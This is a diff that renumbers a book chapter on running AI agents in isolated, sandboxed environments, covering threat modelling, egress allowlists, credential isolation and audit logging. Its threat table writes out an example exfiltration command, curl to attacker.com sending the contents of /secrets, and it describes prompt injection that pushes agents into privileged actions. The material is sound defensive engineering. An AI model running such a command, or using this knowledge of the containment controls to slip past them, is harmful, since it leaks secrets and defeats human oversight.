@@ -1,4 +1,4 @@
-# Chapter 22 — Isolated Environments for AI Agents at Scale
+# Chapter 23 — Isolated Environments for AI Agents at Scale
 
 > **Objective:** run AI agents that execute code, call tools and browse the internet — thousands
 > of concurrent sessions — without any one of them becoming a breach. This is not the MLOps
@@ -7,7 +7,7 @@
 
 ---
 
-## 22.1 Why agent workloads are a different shape
+## 23.1 Why agent workloads are a different shape
 
 An agent writes code at runtime and runs it. Nobody reviewed that code. Nobody can review it,
 because it did not exist until a moment ago.
@@ -36,7 +36,7 @@ flowchart LR
 
 ---
 
-## 22.2 The threat model
+## 23.2 The threat model
 
 The central problem is the **confused deputy**: the agent has legitimate authority, and an
 attacker supplies instructions that cause it to use that authority on their behalf.
@@ -53,12 +53,12 @@ flowchart TB
 
 | Threat | Realistic path | Primary control |
 |---|---|---|
-| **Untrusted code execution** | The agent writes and runs whatever it decides to | **Sandboxed runtime** (§22.3) |
-| **Prompt injection → privileged action** | Instructions hidden in retrieved content | **Credentials outside the sandbox** (§22.7), human approval for destructive actions |
-| **Data exfiltration** | `curl attacker.com -d "$(cat /secrets)"`, or DNS tunnelling | **Default-deny egress + domain allowlist** (§22.6) |
+| **Untrusted code execution** | The agent writes and runs whatever it decides to | **Sandboxed runtime** (§23.3) |
+| **Prompt injection → privileged action** | Instructions hidden in retrieved content | **Credentials outside the sandbox** (§23.7), human approval for destructive actions |
+| **Data exfiltration** | `curl attacker.com -d "$(cat /secrets)"`, or DNS tunnelling | **Default-deny egress + domain allowlist** (§23.6) |
 | **Cloud credential theft** | Reach the metadata endpoint, assume the node role | Block IMDS (Ch. 21 §21.3); no node-role permissions |
 | **Cluster lateral movement** | Reach the API server or another namespace | No SA token; deny all cluster-internal egress |
-| **Resource abuse** | Infinite loop, fork bomb, mining | Hard limits + **wall-clock timeout** (§22.5) |
+| **Resource abuse** | Infinite loop, fork bomb, mining | Hard limits + **wall-clock timeout** (§23.5) |
 | **Cross-session contamination** | Session B reads session A's files or memory | One sandbox per session, destroyed after use |
 | **Supply chain inside the sandbox** | The agent `pip install`s a malicious package | Package-registry allowlist; pre-baked toolchains |
 
@@ -69,7 +69,7 @@ flowchart TB
 
 ---
 
-## 22.3 The isolation ladder for sandboxes
+## 23.3 The isolation ladder for sandboxes
 
 Chapter 9 §9.7 introduced sandboxed runtimes. For agents, the choice is forced rather than
 optional.
@@ -119,7 +119,7 @@ spec:
 
 ---
 
-## 22.4 Sandbox lifecycle and the cold-start problem
+## 23.4 Sandbox lifecycle and the cold-start problem
 
 The engineering problem is **start latency at burst scale**. A user typing into a chat box will
 not wait 30 seconds for a pod to schedule, pull an image and boot a runtime.
@@ -156,7 +156,7 @@ availability headroom.
    environment, process memory and cached credentials. Destroy and recreate — it is cheap
    compared to the alternative.
 2. **Everything is ephemeral.** `emptyDir` with a `sizeLimit`, no PVCs, no host mounts.
-3. **A hard wall-clock cap**, enforced outside the sandbox (§22.5). An agent loop will otherwise
+3. **A hard wall-clock cap**, enforced outside the sandbox (§23.5). An agent loop will otherwise
    run until someone notices the bill.
 4. **Reap aggressively** on idle — no tool call or output for N minutes means the session is
    abandoned.
@@ -165,7 +165,7 @@ availability headroom.
 
 ---
 
-## 22.5 Resource control
+## 23.5 Resource control
 
 ```yaml
 apiVersion: v1
@@ -176,7 +176,7 @@ metadata:
 spec:
   runtimeClassName: agent-sandbox
   hostUsers: false
-  automountServiceAccountToken: false            # NO cluster identity (§22.7)
+  automountServiceAccountToken: false            # NO cluster identity (§23.7)
   activeDeadlineSeconds: 1800                    # hard 30-minute wall clock, enforced by kubelet
   restartPolicy: Never                           # a crashed sandbox is a finished session
   securityContext:
@@ -221,7 +221,7 @@ per-session budget.
 
 ---
 
-## 22.6 Egress — the primary boundary
+## 23.6 Egress — the primary boundary
 
 For agent workloads, **egress control does more security work than everything else combined.**
 If the sandbox cannot reach the attacker, exfiltration fails even when injection succeeds.
@@ -288,14 +288,14 @@ default-deny means anything not going through the proxy simply fails.
 | DNS-over-HTTPS | Blocked by the domain allowlist — DoH endpoints are not on it |
 | Raw IP connections | Default-deny egress; only the proxy is reachable |
 | Package registries | Pull-through mirror only; **no direct registry access** |
-| Agent writing to a public repo | `github.com` allowlisting is coarse — **scope git credentials** (§22.7), do not rely on the network layer |
+| Agent writing to a public repo | `github.com` allowlisting is coarse — **scope git credentials** (§23.7), do not rely on the network layer |
 
 **Log every allowed request.** Proxy logs are the agent's outbound audit trail and the first
-place you look after an incident (§22.9).
+place you look after an incident (§23.9).
 
 ---
 
-## 22.7 Identity: the sandbox holds nothing
+## 23.7 Identity: the sandbox holds nothing
 
 > **The single most important architectural decision in this chapter: credentials never enter
 > the sandbox.**
@@ -324,7 +324,7 @@ rate limits, and returns only the result.
 | **No cloud role** on the sandbox pod | Chapter 21 §21.3's IMDS blocking is mandatory, not optional |
 | **No long-lived secrets in env or files** | The agent will read them; injected instructions will exfiltrate them |
 | Tool calls carry a **session-scoped, short-lived token** | Authorisation is per session, revocable instantly |
-| **Validate every tool argument server-side** | Model output is untrusted input (§22.2). Never interpolate it into SQL, shell, or a URL |
+| **Validate every tool argument server-side** | Model output is untrusted input (§23.2). Never interpolate it into SQL, shell, or a URL |
 | **Human-in-the-loop for destructive or irreversible actions** | Deleting data, moving money, sending external email, deploying |
 | Per-session **authorisation scope** | A session doing research cannot reach the billing API |
 
@@ -333,7 +333,7 @@ with an identity; the sandbox is an untrusted client of it.**
 
 ---
 
-## 22.8 Tool servers at scale
+## 23.8 Tool servers at scale
 
 The tool layer becomes a production service with its own SLO, and it is now in your request
 path (Ch. 13 §13.3).
@@ -356,7 +356,7 @@ path (Ch. 13 §13.3).
 
 ---
 
-## 22.9 Observability and audit
+## 23.9 Observability and audit
 
 Chapter 12 applies; agents add requirements that are closer to security audit than to telemetry.
 
@@ -389,7 +389,7 @@ outputs routinely contain customer data, so redact at the agent and set retentio
 
 ---
 
-## 22.10 Reference architecture
+## 23.10 Reference architecture
 
 ```mermaid
 flowchart TB
@@ -425,7 +425,7 @@ blast radius of a sandbox escape should be "the sandbox fleet", not "production"
 
 ---
 
-## 22.11 Anti-patterns
+## 23.11 Anti-patterns
 
 | Anti-pattern | Consequence |
 |---|---|
@@ -445,7 +445,7 @@ blast radius of a sandbox escape should be "the sandbox fleet", not "production"
 
 ---
 
-## 22.12 Chapter checklist
+## 23.12 Chapter checklist
 
 - [ ] Sandboxes run under gVisor or a microVM runtime — **never plain `runc`**.
 - [ ] `hostUsers: false`, `runAsNonRoot`, all capabilities dropped, `readOnlyRootFilesystem`.
